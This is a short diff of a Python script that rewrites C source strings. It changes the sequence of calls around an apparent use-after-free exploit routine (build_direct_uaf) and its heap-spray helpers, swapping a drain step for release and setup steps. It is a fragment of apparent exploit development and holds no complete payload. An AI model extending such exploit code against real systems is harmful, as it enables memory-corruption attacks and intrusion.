@@ -1069,7 +1069,8 @@ def main():
     )
     _sd_new = (
         "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
-        "    spray_drain();\n"
+        "    spray_release();\n"
+        "    spray_setup();\n"
         "    spray_spread(spray_n, spread_ms, spray_buf);"
     )
     if text.count(_sd_old) != 1:
